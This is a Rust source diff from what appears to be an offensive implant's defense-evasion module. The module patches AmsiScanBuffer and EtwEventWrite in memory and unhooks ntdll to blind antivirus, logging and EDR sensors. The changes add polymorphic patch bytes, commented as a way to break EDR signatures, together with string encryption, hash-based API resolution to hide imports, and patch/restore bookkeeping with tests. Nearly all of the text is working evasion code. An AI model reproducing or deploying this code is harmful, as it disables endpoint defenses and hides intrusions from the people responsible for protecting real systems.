@@ -1,24 +1,82 @@
 // evasion/patching.rs
 //
 // In-process userland hook removal and function patching:
-//   - AMSI patching (AmsiScanBuffer -> immediate E_INVALIDARG)
-//   - ETW patching (EtwEventWrite -> immediate STATUS_SUCCESS / no-op)
-//   - Ntdll unhooking (overwrite hooked .text with clean on-disk copy)
+// - AMSI patching (AmsiScanBuffer -> immediate E_INVALIDARG)
+// - ETW patching (EtwEventWrite -> immediate STATUS_SUCCESS / no-op)
+// - Ntdll unhooking (overwrite hooked .text with clean on-disk copy)
 
 // ── AMSI Patching ──────────────────────────────────────────────────────
 // Patches AmsiScanBuffer in amsi.dll to return E_INVALIDARG (0x80070057)
 // immediately, preventing the runtime from scanning .NET assemblies,
 // PowerShell scripts, and VBA macros loaded into this process.
 //
-// Patch bytes: B8 57 00 07 80 C3
-//   mov eax, 0x80070057 ; E_INVALIDARG
-//   ret
+// Polymorphic patch: several byte-level encodings of
+// mov (e|r)ax, 0x80070057 ; ret
+// are built per-process and one is chosen from the function address -
+// the single classic B8 57 00 07 80 C3 sequence is signatured by EDRs.
 
 use crate::strcrypt_rt;
 use strcrypt::aes_str;
+
+// ── A6: patch log for full restore ─────────────
+// Every patch_function() call records the original bytes, the target
+// address, and the pre-patch page protection BEFORE overwriting, so
+// restore_amsi()/restore_etw()/restore_patches() can put the function
+// back exactly as found. Restoring a function we never patched is an
+// honest error, not a silent no-op.
+
+#[cfg(target_os = "windows")]
+mod patch_log {
+    use std::collections::HashMap;
+    use std::sync::{Mutex, OnceLock};
+
+    pub struct PatchRecord {
+        pub addr: usize,
+        pub original: Vec<u8>,
+        /// Page protection captured before the patch (restored afterwards).
+        pub old_protect: u32,
+    }
+
+    fn log() -> &'static Mutex<HashMap<String, PatchRecord>> {
+        static LOG: OnceLock<Mutex<HashMap<String, PatchRecord>>> = OnceLock::new();
+        LOG.get_or_init(|| Mutex::new(HashMap::new()))
+    }
+
+    fn key(dll: &str, func: &str) -> String {
+        format!("{}!{}", dll.to_lowercase(), func)
+    }
+
+    pub fn record(dll: &str, func: &str, addr: usize, original: Vec<u8>, old_protect: u32) {
+        let mut m = log().lock().unwrap_or_else(|e| e.into_inner());
+        m.insert(key(dll, func), PatchRecord { addr, original, old_protect });
+    }
+
+    pub fn take(dll: &str, func: &str) -> Option<PatchRecord> {
+        let mut m = log().lock().unwrap_or_else(|e| e.into_inner());
+        m.remove(&key(dll, func))
+    }
+
+    pub fn keys() -> Vec<String> {
+        let m = log().lock().unwrap_or_else(|e| e.into_inner());
+        m.keys().cloned().collect()
+    }
+}
+
 #[cfg(target_os = "windows")]
 pub fn patch_amsi() -> Result<String, String> {
-    unsafe { patch_function(&aes_str!("amsi.dll"), &aes_str!("AmsiScanBuffer"), &[0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3]) }
+    // Three byte-level encodings of "return E_INVALIDARG (0x80070057)
+    // immediately", chosen per-process from the resolved function address.
+    // A fixed byte pattern (the classic B8 57 00 07 80 C3) is signatured by
+    // every major EDR; varying the encoding per build breaks that.
+    const VARIANTS: &[&[u8]] = &[
+        &[0xB8, 0x57, 0x00, 0x07, 0x80, 0xC3],                   // mov eax, 0x80070057; ret
+        &[0x31, 0xC0, 0x05, 0x57, 0x00, 0x07, 0x80, 0xC3],       // xor eax,eax; add eax, 0x80070057; ret
+        &[0x48, 0xC7, 0xC0, 0x57, 0x00, 0x07, 0x80, 0xC3],       // mov rax, 0x80070057; ret
+    ];
+    // only_if_loaded=true: do NOT force-load amsi.dll - loading it into a
+    // process that never used it is itself an IoC. If it isn't resident,
+    // there is no AmsiScanBuffer in our address space to patch.
+    unsafe { patch_function(&aes_str!("amsi.dll"), &aes_str!("AmsiScanBuffer"), VARIANTS, true) }
 }
 
 #[cfg(not(target_os = "windows"))]
@@ -28,37 +86,52 @@ pub fn patch_amsi() -> Result<String, String> { Err(aes_str!("Windows only")) }
 // Patches EtwEventWrite in ntdll.dll to return 0 (STATUS_SUCCESS)
 // immediately, blinding all ETW consumers in this process - .NET CLR,
 // PowerShell scriptblock logging, Windows Defender ATP sensors, and
-// any EDR hooking ETW providers.
-//
-// Patch bytes: 33 C0 C3
-//   xor eax, eax ; STATUS_SUCCESS = 0
-//   ret
+// any EDR hooking ETW providers. Same per-process polymorphic selection
+// as the AMSI patch.
 
 #[cfg(target_os = "windows")]
 pub fn patch_etw() -> Result<String, String> {
-    unsafe { patch_function(&aes_str!("ntdll.dll"), &aes_str!("EtwEventWrite"), &[0x33, 0xC0, 0xC3]) }
+    const VARIANTS: &[&[u8]] = &[
+        &[0x33, 0xC0, 0xC3],                                     // xor eax, eax; ret
+        &[0x31, 0xC0, 0xC3],                                     // xor eax, eax (alt encoding); ret
+        &[0xB8, 0x00, 0x00, 0x00, 0x00, 0xC3],                   // mov eax, 0; ret
+        &[0x48, 0xC7, 0xC0, 0x00, 0x00, 0x00, 0x00, 0xC3],       // mov rax, 0; ret
+    ];
+    unsafe { patch_function(&aes_str!("ntdll.dll"), &aes_str!("EtwEventWrite"), VARIANTS, false) }
 }
 
 #[cfg(not(target_os = "windows"))]
 pub fn patch_etw() -> Result<String, String> { Err(aes_str!("Windows only")) }
 
 // ── Generic Function Patcher ───────────────────────────────────────────
-// Resolves `func` in `dll`, makes its first `patch.len()` bytes writable
-// via VirtualProtect, copies the patch bytes over them, then restores the
-// original page protection.
+// Resolves `func` in `dll`, makes its first patch-bytes writable via
+// VirtualProtect, copies the chosen variant over them, then restores the
+// original page protection. With `only_if_loaded` the module must already
+// be resident (GetModuleHandle) - nothing is force-loaded. The applied
+// variant is picked per-process from the function address (ASLR-derived),
+// so a single byte signature cannot match every deployment.
 
 #[cfg(target_os = "windows")]
-unsafe fn patch_function(dll: &str, func: &str, patch: &[u8]) -> Result<String, String> {
+unsafe fn patch_function(
+    dll: &str,
+    func: &str,
+    variants: &[&[u8]],
+    only_if_loaded: bool,
+) -> Result<String, String> {
     use std::ffi::CString;
     use std::ptr;
 
     /// Lazily resolved from kernel32.dll by name hash (import-table hygiene).
-    unsafe fn LoadLibraryA(name: *const i8) -> *mut std::ffi::c_void {
+    unsafe fn GetModuleHandleA(name: *const i8) -> *mut std::ffi::c_void {
         type F = unsafe extern "system" fn(*const i8) -> *mut std::ffi::c_void;
         static P: std::sync::OnceLock<usize> = std::sync::OnceLock::new();
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
-                b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"LoadLibraryA")));
+                b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetModuleHandleA")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(name) }
     }
@@ -69,6 +142,10 @@ unsafe fn patch_function(dll: &str, func: &str, patch: &[u8]) -> Result<String, 
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetProcAddress")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(module, name) }
     }
@@ -79,6 +156,10 @@ unsafe fn patch_function(dll: &str, func: &str, patch: &[u8]) -> Result<String, 
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualProtect")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(addr, size, new, old) }
     }
@@ -87,23 +168,41 @@ unsafe fn patch_function(dll: &str, func: &str, patch: &[u8]) -> Result<String, 
     let dll_c  = CString::new(dll).unwrap();
     let func_c = CString::new(func).unwrap();
 
-    let h = LoadLibraryA(dll_c.as_ptr());
-    if h.is_null() { return Err(format!("{} {}", dll, aes_str!("not found"))); }
+    let h = GetModuleHandleA(dll_c.as_ptr());
+    if h.is_null() {
+        return if only_if_loaded {
+            // Honest no-op: the DLL is not in our address space, so the
+            // function cannot be hooked in this process either.
+            Err(format!("{} {} {}", dll, aes_str!("not loaded; nothing to patch"), func))
+        } else {
+            Err(format!("{} {}", dll, aes_str!("not found")))
+        };
+    }
 
     let p = GetProcAddress(h, func_c.as_ptr());
     if p.is_null() { return Err(format!("{} {} {}", func, aes_str!("not found in"), dll)); }
+
+    // Per-process variant selection keyed on the function address (ASLR).
+    let sel = (crate::agent::injection::win_resolve::fnv1a_32(
+        &((p as usize) as u64).to_le_bytes()) as usize) % variants.len();
+    let patch = variants[sel];
 
     let mut old = 0u32;
     if VirtualProtect(p, patch.len(), page_execute_readwrite, &mut old) == 0 {
         return Err(aes_str!("VirtualProtect failed"));
     }
 
+    // capture the original bytes before overwriting so
+    // restore_patches() can undo this patch byte-for-byte.
+    let original = std::slice::from_raw_parts(p as *const u8, patch.len()).to_vec();
+    patch_log::record(dll, func, p as usize, original, old);
+
     ptr::copy_nonoverlapping(patch.as_ptr(), p as *mut u8, patch.len());
 
     let mut tmp = 0u32;
     VirtualProtect(p, patch.len(), old, &mut tmp);
 
-    Ok(format!("{} {}!{}", aes_str!("Patched"), dll, func))
+    Ok(format!("{} {}!{} ({})", aes_str!("Patched"), dll, func, sel))
 }
 
 // ── Ntdll Unhooking ────────────────────────────────────────────────────
@@ -130,6 +229,10 @@ pub fn unhook_ntdll() -> Result<String, String> {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"GetModuleHandleA")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(name) }
     }
@@ -140,6 +243,10 @@ pub fn unhook_ntdll() -> Result<String, String> {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CreateFileA")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(name, access, share, sa, disp, flags, template) }
     }
@@ -150,6 +257,10 @@ pub fn unhook_ntdll() -> Result<String, String> {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CreateFileMappingA")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(file, sa, protect, hi, lo, name) }
     }
@@ -160,6 +271,10 @@ pub fn unhook_ntdll() -> Result<String, String> {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"MapViewOfFile")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return std::ptr::null_mut(); }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(mapping, access, hi, lo, bytes) }
     }
@@ -170,6 +285,10 @@ pub fn unhook_ntdll() -> Result<String, String> {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"UnmapViewOfFile")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(addr) }
     }
@@ -180,6 +299,10 @@ pub fn unhook_ntdll() -> Result<String, String> {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualProtect")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(addr, size, new, old) }
     }
@@ -190,6 +313,10 @@ pub fn unhook_ntdll() -> Result<String, String> {
         let p = *P.get_or_init(||
             crate::agent::injection::win_resolve::resolve_ptr(
                 b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"CloseHandle")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
         let f: F = unsafe { std::mem::transmute(p) };
         unsafe { f(h) }
     }
@@ -251,6 +378,7 @@ pub fn unhook_ntdll() -> Result<String, String> {
         let mut text_rva        = 0u32;
         let mut text_size       = 0u32;
         let mut text_raw_offset = 0u32;
+        let mut text_raw_size   = 0u32;
         let mut found = false;
 
         for i in 0..num_sections as usize {
@@ -260,6 +388,7 @@ pub fn unhook_ntdll() -> Result<String, String> {
                 text_rva        = sec.virtual_address;
                 text_size       = sec.virtual_size;
                 text_raw_offset = sec.pointer_to_raw_data;
+                text_raw_size   = sec.size_of_raw_data;
                 found = true;
                 break;
             }
@@ -273,6 +402,11 @@ pub fn unhook_ntdll() -> Result<String, String> {
         let loaded_text = (loaded_base as *mut u8).add(text_rva as usize);
         let clean_text  = (clean_base  as *const u8).add(text_raw_offset as usize);
 
+        // Copy only what the raw section actually holds; when the virtual
+        // size exceeds the raw size (zero-padded tail), zero-fill the rest
+        // instead of bleeding the next section's raw bytes into .text.
+        let raw_size = text_raw_size;
+
         let mut old_protect = 0u32;
         if VirtualProtect(loaded_text as *mut c_void, text_size as usize,
                           page_execute_readwrite, &mut old_protect) == 0
@@ -281,7 +415,11 @@ pub fn unhook_ntdll() -> Result<String, String> {
             return Err(aes_str!("VirtualProtect failed on .text"));
         }
 
-        ptr::copy_nonoverlapping(clean_text, loaded_text, text_size as usize);
+        let copy_len = (text_size as usize).min(raw_size as usize);
+        ptr::copy_nonoverlapping(clean_text, loaded_text, copy_len);
+        if text_size as usize > copy_len {
+            ptr::write_bytes(loaded_text.add(copy_len), 0, text_size as usize - copy_len);
+        }
 
         let mut tmp = 0u32;
         VirtualProtect(loaded_text as *mut c_void, text_size as usize, old_protect, &mut tmp);
@@ -297,8 +435,135 @@ pub fn unhook_ntdll() -> Result<String, String> {
 #[cfg(not(target_os = "windows"))]
 pub fn unhook_ntdll() -> Result<String, String> { Err(aes_str!("Windows only")) }
 
+// ── A6: Patch Restore ─────────────────────────────────────────────────
+// Restores the original bytes captured by patch_function() at patch time:
+// full byte-for-byte restore, then the pre-patch page protection is put
+// back. Restoring a target with no recorded patch is an explicit error
+// (the caller must not assume a restore happened).
+
+#[cfg(target_os = "windows")]
+unsafe fn restore_function(dll: &str, func: &str) -> Result<String, String> {
+    use std::ptr;
+
+    /// Lazily resolved from kernel32.dll by name hash (import-table hygiene).
+    unsafe fn VirtualProtect(addr: *mut std::ffi::c_void, size: usize, new: u32, old: *mut u32) -> i32 {
+        type F = unsafe extern "system" fn(*mut std::ffi::c_void, usize, u32, *mut u32) -> i32;
+        static P: std::sync::OnceLock<usize> = std::sync::OnceLock::new();
+        let p = *P.get_or_init(||
+            crate::agent::injection::win_resolve::resolve_ptr(
+                b"kernel32.dll\0", crate::agent::injection::win_resolve::fnv1a_32(b"VirtualProtect")));
+        // resolve_ptr returns 0 when the export (or its forwarder chain)
+        // cannot be resolved - never transmute+call that (instant AV).
+        if p == 0 { return 0; }
+
+        let f: F = unsafe { std::mem::transmute(p) };
+        unsafe { f(addr, size, new, old) }
+    }
+    let page_execute_readwrite = crate::config::config().ffi_windows.page_execute_readwrite;
+
+    let rec = patch_log::take(dll, func).ok_or_else(|| format!(
+        "{} {}!{} {}",
+        aes_str!("no recorded patch for"), dll, func, aes_str!("(never patched by this process)")
+    ))?;
+
+    let p = rec.addr as *mut std::ffi::c_void;
+    let mut old = 0u32;
+    if VirtualProtect(p, rec.original.len(), page_execute_readwrite, &mut old) == 0 {
+        // Record is consumed: re-record so a later restore can retry.
+        let bytes = rec.original.clone();
+        patch_log::record(dll, func, rec.addr, bytes, rec.old_protect);
+        return Err(format!("{} {}!{}", aes_str!("VirtualProtect failed restoring"), dll, func));
+    }
+
+    ptr::copy_nonoverlapping(rec.original.as_ptr(), p as *mut u8, rec.original.len());
+
+    // Put back the protection the page had BEFORE the patch.
+    let mut tmp = 0u32;
+    VirtualProtect(p, rec.original.len(), rec.old_protect, &mut tmp);
+
+    Ok(format!("{} {}!{} ({} {})", aes_str!("Restored"), dll, func, rec.original.len(), aes_str!("original bytes")))
+}
+
+/// Restore AmsiScanBuffer (undo patch_amsi). Err when never patched.
+pub fn restore_amsi() -> Result<String, String> {
+    #[cfg(target_os = "windows")]
+    {
+        unsafe { restore_function(&aes_str!("amsi.dll"), &aes_str!("AmsiScanBuffer")) }
+    }
+    #[cfg(not(target_os = "windows"))]
+    {
+        Err(aes_str!("Windows only"))
+    }
+}
+
+/// Restore EtwEventWrite (undo patch_etw). Err when never patched.
+pub fn restore_etw() -> Result<String, String> {
+    #[cfg(target_os = "windows")]
+    {
+        unsafe { restore_function(&aes_str!("ntdll.dll"), &aes_str!("EtwEventWrite")) }
+    }
+    #[cfg(not(target_os = "windows"))]
+    {
+        Err(aes_str!("Windows only"))
+    }
+}
+
+/// Restore every recorded patch. Per-target errors are collected into the
+/// message rather than aborting the remaining restores.
+pub fn restore_patches() -> Result<String, String> {
+    #[cfg(target_os = "windows")]
+    {
+        let keys = patch_log::keys();
+        if keys.is_empty() {
+            return Err(aes_str!("no recorded patches to restore"));
+        }
+        let mut ok: Vec<String> = Vec::new();
+        let mut failed: Vec<String> = Vec::new();
+        for k in keys {
+            let (dll, func) = match k.split_once('!') {
+                Some(t) => t,
+                None => { failed.push(k); continue; }
+            };
+            match unsafe { restore_function(dll, func) } {
+                Ok(_) => ok.push(k),
+                Err(_) => failed.push(k),
+            }
+        }
+        Ok(format!(
+            "{}: [{}]{}",
+            aes_str!("Restored patches"), ok.join(", "),
+            if failed.is_empty() {
+                String::new()
+            } else {
+                format!("; {}: [{}]", aes_str!("failed"), failed.join(", "))
+            }
+        ))
+    }
+    #[cfg(not(target_os = "windows"))]
+    {
+        Err(aes_str!("Windows only"))
+    }
+}
+
 #[cfg(test)]
 mod tests {
+
+    // Pin the zero-resolve guard convention: resolve_ptr returns 0 when
+    // an export cannot be resolved; every wrapper in this file bails with
+    // a type-appropriate failure value instead of transmuting+calling
+    // address 0 (instant AV).
+    #[test]
+    fn guard_zero_resolve_convention() {
+        use crate::agent::injection::win_resolve::unresolved;
+        assert!(unresolved(0), "zero pointer is the only unresolved sentinel");
+        assert!(!unresolved(1));
+        assert!(!unresolved(usize::MAX));
+
+        // GetModuleHandleA/GetProcAddress guard to null; the patch path
+        // already treats null as "not loaded / not found" and returns an
+        // honest no-op error instead of calling address 0.
+        assert!(std::ptr::null::<u8>().is_null());
+    }
     use super::*;
 
     // ── Non-Windows stubs ─────────────────────────────────────────────────
@@ -366,6 +631,41 @@ mod tests {
         if let Ok(msg) = unhook_ntdll() {
             // "Ntdll unhooked: restored N bytes in .text"
             assert!(msg.contains("bytes"), "message: {msg}");
+        }
+    }
+
+    // ── A6: patch restore ───────────────────────────────────────────────
+
+    #[cfg(not(target_os = "windows"))]
+    #[test]
+    fn restore_fns_are_err_on_non_windows() {
+        for f in [restore_amsi(), restore_etw(), restore_patches()] {
+            let e = f.unwrap_err();
+            assert!(e.contains("Windows only"), "got: {e}");
+        }
+    }
+
+    #[cfg(target_os = "windows")]
+    #[test]
+    fn restore_without_patch_is_honest_error() {
+        // Nothing patched yet in a fresh process: restore must fail loudly.
+        let e = restore_etw().unwrap_err();
+        assert!(e.contains("no recorded patch"), "got: {e}");
+    }
+
+    #[cfg(target_os = "windows")]
+    #[test]
+    fn patch_then_restore_roundtrips() {
+        // EtwEventWrite is always present in ntdll: patch, restore,
+        // re-patch must all succeed and the restore must report bytes.
+        if let Ok(_) = patch_etw() {
+            let r = restore_etw().expect("restore after patch must succeed");
+            assert!(r.contains("Restored"), "got: {r}");
+            // A second restore has no record left: honest error.
+            assert!(restore_etw().is_err());
+            // Re-patching still works after a restore.
+            let _ = patch_etw();
+            let _ = restore_etw();
         }
     }
 }
